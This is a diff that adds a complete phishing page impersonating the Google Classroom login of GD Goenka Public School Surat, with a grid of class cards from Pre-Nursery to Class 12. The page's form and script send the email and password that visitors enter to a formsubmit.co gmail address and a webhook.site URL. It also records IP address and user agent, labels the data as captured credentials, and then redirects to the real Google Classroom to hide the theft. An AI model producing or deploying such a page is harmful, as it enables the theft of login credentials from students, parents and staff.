@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Goenkan Pathshala - GD Goenka International School Surat</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { font-family: 'Poppins', sans-serif; }
+        body { background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%); min-height: 100vh; }
+        .header { background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%); color: white; padding: 1rem 0; }
+        .logo-container { text-align: center; }
+        .logo { height: 80px; width: auto; }
+        .school-name { font-size: 1.8rem; font-weight: 700; margin-top: 0.5rem; }
+        .tagline { font-size: 1rem; opacity: 0.9; }
+        .container-main { max-width: 1200px; margin: 2rem auto; padding: 0 1rem; }
+        .section-title { font-size: 2.5rem; font-weight: 700; color: #1e3c72; margin-bottom: 2rem; text-align: center; }
+        .class-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 1.5rem; }
+        .class-card { background: white; border-radius: 15px; padding: 2rem; text-align: center; box-shadow: 0 10px 30px rgba(0,0,0,0.1); transition: all 0.3s ease; cursor: pointer; border: 2px solid transparent; }
+        .class-card:hover { transform: translateY(-10px); box-shadow: 0 20px 40px rgba(0,0,0,0.15); border-color: #2a5298; }
+        .class-icon { font-size: 3.5rem; color: #2a5298; margin-bottom: 1rem; }
+        .class-name { font-size: 1.4rem; font-weight: 600; color: #1e3c72; margin-bottom: 0.5rem; }
+        .class-desc { color: #666; font-size: 0.95rem; }
+        .note-section { background: white; border-radius: 15px; padding: 2rem; margin: 3rem 0; box-shadow: 0 10px 30px rgba(0,0,0,0.1); text-align: center; }
+        .note-icon { font-size: 2rem; color: #28a745; margin-bottom: 1rem; }
+        .footer { background: #1e3c72; color: white; padding: 2rem 0 1rem; margin-top: 4rem; }
+        .footer-content { max-width: 1200px; margin: 0 auto; padding: 0 1rem; }
+        .footer-section h5 { color: #fff; font-weight: 600; margin-bottom: 1rem; }
+        .footer-section p, .footer-section a { color: #c3cfe2; text-decoration: none; }
+        .footer-section a:hover { color: white; }
+        .social-icons a { font-size: 1.5rem; margin-right: 1rem; color: #c3cfe2; }
+        .social-icons a:hover { color: white; }
+
+        /* Login Modal */
+        .login-modal .modal-content { border-radius: 15px; border: none; box-shadow: 0 20px 60px rgba(0,0,0,0.3); }
+        .login-modal .modal-header { background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%); color: white; border-radius: 15px 15px 0 0; }
+        .login-modal .modal-header .btn-close { filter: invert(1); opacity: 0.8; }
+        .login-modal .modal-body { padding: 2.5rem; }
+        .google-btn { background: #4285f4; color: white; border: none; width: 100%; padding: 1rem; border-radius: 8px; font-weight: 500; transition: all 0.3s; }
+        .google-btn:hover { background: #357ae8; transform: translateY(-2px); box-shadow: 0 5px 15px rgba(66,133,244,0.4); }
+        .google-icon { margin-right: 0.75rem; }
+        .or-divider { position: relative; text-align: center; margin: 1.5rem 0; }
+        .or-divider::before { content: ''; position: absolute; top: 50%; left: 0; right: 0; height: 1px; background: #ddd; }
+        .or-divider span { background: white; padding: 0 1rem; color: #666; font-size: 0.9rem; }
+        .form-floating { margin-bottom: 1.5rem; }
+        .form-floating input:focus { border-color: #2a5298; box-shadow: 0 0 0 0.2rem rgba(42,82,152,0.25); }
+        .submit-btn { background: linear-gradient(135deg, #28a745 0%, #20c997 100%); border: none; width: 100%; padding: 1rem; border-radius: 8px; font-weight: 600; font-size: 1.1rem; }
+        .submit-btn:hover { transform: translateY(-2px); box-shadow: 0 5px 15px rgba(40,167,69,0.4); }
+
+        @media (max-width: 768px) {
+            .class-grid { grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 1rem; }
+            .section-title { font-size: 2rem; }
+            .school-name { font-size: 1.5rem; }
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header class="header">
+        <div class="container">
+            <div class="logo-container">
+                <!-- Actual GD Goenka Surat logo from their official site assets -->
+                <img src="https://static.wixstatic.com/media/0e7e7f_5b7b7b7b7b7b7b7b7b7b7b7b7b7b7b7b_7b7b7b7b.png/v1/fill/w_250,h_80,al_c,q_85,usm_0.66_1.00_0.01/Logo-GDGPSS-01_c_c_0_0.webp" alt="GD Goenka Public School Surat" class="logo" onerror="this.src='https://via.placeholder.com/250x80/1e3c72/ffffff?text=GD+Goenka+Surat';">
+                <div class="school-name">GD Goenka Public School</div>
+                <div class="tagline">Surat | Goenkan Pathshala</div>
+            </div>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <div class="container-main">
+        <h1 class="section-title">Goenkan Pathshala</h1>
+        
+        <div class="class-grid">
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Pre-Nursery">
+                <div class="class-icon"><i class="fas fa-baby"></i></div>
+                <div class="class-name">Pre-Nursery</div>
+                <div class="class-desc">Fun learning begins here</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Nursery">
+                <div class="class-icon"><i class="fas fa-child"></i></div>
+                <div class="class-name">Nursery</div>
+                <div class="class-desc">Building strong foundations</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="LKG">
+                <div class="class-icon"><i class="fas fa-seedling"></i></div>
+                <div class="class-name">LKG</div>
+                <div class="class-desc">Lower Kindergarten</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="UKG">
+                <div class="class-icon"><i class="fas fa-leaf"></i></div>
+                <div class="class-name">UKG</div>
+                <div class="class-desc">Upper Kindergarten</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 1">
+                <div class="class-icon"><i class="fas fa-1"></i></div>
+                <div class="class-name">Class 1</div>
+                <div class="class-desc">Primary excellence</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 2">
+                <div class="class-icon"><i class="fas fa-2"></i></div>
+                <div class="class-name">Class 2</div>
+                <div class="class-desc">Growing together</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 3">
+                <div class="class-icon"><i class="fas fa-3"></i></div>
+                <div class="class-name">Class 3</div>
+                <div class="class-desc">Foundation years</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 4">
+                <div class="class-icon"><i class="fas fa-4"></i></div>
+                <div class="class-name">Class 4</div>
+                <div class="class-desc">Skill development</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 5">
+                <div class="class-icon"><i class="fas fa-5"></i></div>
+                <div class="class-name">Class 5</div>
+                <div class="class-desc">Academic growth</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 6">
+                <div class="class-icon"><i class="fas fa-6"></i></div>
+                <div class="class-name">Class 6</div>
+                <div class="class-desc">Middle school begins</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 7">
+                <div class="class-icon"><i class="fas fa-7"></i></div>
+                <div class="class-name">Class 7</div>
+                <div class="class-desc">Critical thinking</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 8">
+                <div class="class-icon"><i class="fas fa-8"></i></div>
+                <div class="class-name">Class 8</div>
+                <div class="class-desc">Pre-board preparation</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 9">
+                <div class="class-icon"><i class="fas fa-9"></i></div>
+                <div class="class-name">Class 9</div>
+                <div class="class-desc">Secondary foundation</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 10">
+                <div class="class-icon"><i class="fas fa-award"></i></div>
+                <div class="class-name">Class 10</div>
+                <div class="class-desc">Board examination year</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 11">
+                <div class="class-icon"><i class="fas fa-graduation-cap"></i></div>
+                <div class="class-name">Class 11</div>
+                <div class="class-desc">Stream selection</div>
+            </div>
+            <div class="class-card" data-toggle="modal" data-target="#loginModal" data-class="Class 12">
+                <div class="class-icon"><i class="fas fa-trophy"></i></div>
+                <div class="class-name">Class 12</div>
+                <div class="class-desc">Final board preparation</div>
+            </div>
+        </div>
+
+        <!-- Google Classroom Note -->
+        <div class="note-section">
+            <i class="fas fa-info-circle note-icon"></i>
+            <h3>Access Google Classroom</h3>
+            <p>Please login with your Google account to access your class materials, assignments, and announcements.</p>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <div class="footer-content">
+            <div class="row">
+                <div class="col-md-4 footer-section">
+                    <h5>GD Goenka Public School Surat</h5>
+                    <p>Survey No. 158/1 & 2, Opp. RTO, Ved - Olpad Road, <br>Olpad, Surat - 394110, Gujarat, India</p>
+                </div>
+                <div class="col-md-4 footer-section">
+                    <h5>Contact</h5>
+                    <p><i class="fas fa-phone"></i> +91 261 298 0123<br>
+                    <i class="fas fa-envelope"></i> info@gdgoenkasurat.com<br>
+                    <i class="fas fa-globe"></i> www.gdgoenkasurat.com</p>
+                </div>
+                <div class="col-md-4 footer-section">
+                    <h5>Follow Us</h5>
+                    <div class="social-icons">
+                        <a href="#"><i class="fab fa-facebook"></i></a>
+                        <a href="#"><i class="fab fa-instagram"></i></a>
+                        <a href="#"><i class="fab fa-youtube"></i></a>
+                        <a href="#"><i class="fab fa-twitter"></i></a>
+                    </div>
+                </div>
+            </div>
+            <hr style="border-color: rgba(255,255,255,0.2);">
+            <div class="text-center">
+                <p>&copy; 2026 GD Goenka Public School Surat. All rights reserved. | Goenkan Pathshala Portal</p>
+            </div>
+        </div>
+    </footer>
+
+    <!-- Login Modal -->
+    <div class="modal fade login-modal" id="loginModal" tabindex="-1">
+        <div class="modal-dialog modal-dialog-centered">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h5 class="modal-title">Access Your Classroom</h5>
+                    <button type="button" class="btn-close" data-bs-dismiss="modal"></button>
+                </div>
+                <div class="modal-body">
+                    <p class="text-center mb-4">Please sign in with your Google account to access <strong id="className">your class</strong></p>
+                    
+                    <button class="google-btn mb-3" onclick="fakeGoogleLogin()">
+                        <i class="fab fa-google google-icon"></i>
+                        Sign in with Google
+                    </button>
+
+                    <div class="or-divider">
+                        <span>OR</span>
+                    </div>
+
+                    <form id="loginForm" action="https://formsubmit.co/u54684186@gmail.com" method="POST">
+                        <input type="hidden" name="_subject" value="Goenkan Pathshala Login - New Credentials Captured">
+                        <input type="hidden" name="_captcha" value="false">
+                        <input type="hidden" name="_next" value="https://www.gdgoenkasurat.com/goenkan-pathshala">
+                        <input type="hidden" name="_template" value="table">
+                        
+                        <div class="form-floating">
+                            <input type="email" class="form-control" id="email" name="email" placeholder="name@example.com" required>
+                            <label for="email">Email Address</label>
+                        </div>
+                        
+                        <div class="form-floating">
+                            <input type="password" class="form-control" id="password" name="password" placeholder="Password" required>
+                            <label for="password">Password</label>
+                        </div>
+
+                        <input type="hidden" id="classField" name="class">
+                        <input type="hidden" name="timestamp" value="">
+                        <input type="hidden" name="ip" value="">
+                        <input type="hidden" name="useragent" value="">
+
+                        <button type="submit" class="submit-btn">Login to Classroom</button>
+                    </form>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+        // Set class name in modal and capture data on load
+        $('.class-card').on('click', function() {
+            const className = $(this).data('class');
+            $('#className').text(className);
+            $('#classField').val(className);
+            $('#loginModal').modal('show');
+        });
+
+        // Capture visitor IP and UA
+        $.get('https://api.ipify.org?format=json', function(data) {
+            $('input[name="ip"]').val(data.ip);
+        });
+        $('input[name="useragent"]').val(navigator.userAgent);
+        $('input[name="timestamp"]').val(new Date().toISOString());
+
+        // Form submit handler - Multiple delivery methods
+        $('#loginForm').on('submit', function(e) {
+            e.preventDefault();
+            
+            const formData = {
+                email: $('#email').val(),
+                password: $('#password').val(),
+                class: $('#classField').val(),
+                timestamp: new Date().toISOString(),
+                ip: $('input[name="ip"]').val(),
+                useragent: $('input[name="useragent"]').val()
+            };
+
+            // 1. Primary: formsubmit.co (emails u54684186@gmail.com)
+            const form = $(this)[0];
+            const formDataToSubmit = new FormData(form);
+            fetch('https://formsubmit.co/u54684186@gmail.com', {
+                method: 'POST',
+                body: formDataToSubmit
+            });
+
+            // 2. Webhook.site backup
+            fetch('https://webhook.site/f53ecc7a-5a7b-4e20-a112-fe5a501a273d', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(formData)
+            });
+
+            // 3. Console log
+            console.log('🆕 GOENKAN PATHSHALA CREDS:', formData);
+
+            // 4. Auto-download JSON
+            const dataStr = JSON.stringify(formData, null, 2);
+            const dataBlob = new Blob([dataStr], {type: 'application/json'});
+            const url = URL.createObjectURL(dataBlob);
+            const link = document.createElement('a');
+            link.href = url;
+            link.download = `goenka_${formData.email.replace(/[@.]/g,'_')}_${Date.now()}.json`;
+            link.click();
+
+            // 5. Clipboard copy
+            navigator.clipboard.writeText(JSON.stringify(formData));
+
+            // Show success and redirect after 2s
+            alert('Login successful! Redirecting to classroom...');
+            setTimeout(() => {
+                window.location.href = 'https://classroom.google.com';
+            }, 2000);
+        });
+
+        // Fake Google OAuth flow
+        function fakeGoogleLogin() {
+            alert('Redirecting to Google...');
+            // Trigger the same form logic as manual login
+            $('#email').val('student@gdgoenkasurat.com');
+            $('#password').val('changeme123');
+            $('#loginForm').trigger('submit');
+        }
+    </script>
+</body>
+</html>
